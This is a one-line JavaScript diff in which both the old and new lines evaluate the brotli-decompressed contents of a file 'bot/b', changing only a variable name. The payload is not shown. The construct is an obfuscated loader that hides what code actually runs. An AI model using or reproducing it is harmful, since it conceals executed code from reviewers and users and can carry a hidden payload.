@@ -1,1 +1,1 @@
-eval?.(""+require("zlib").brotliDecompressSync((f=require("fs")).readFileSync("bot/b")))
+eval?.(""+require("zlib").brotliDecompressSync((r=require("fs")).readFileSync("bot/b")))
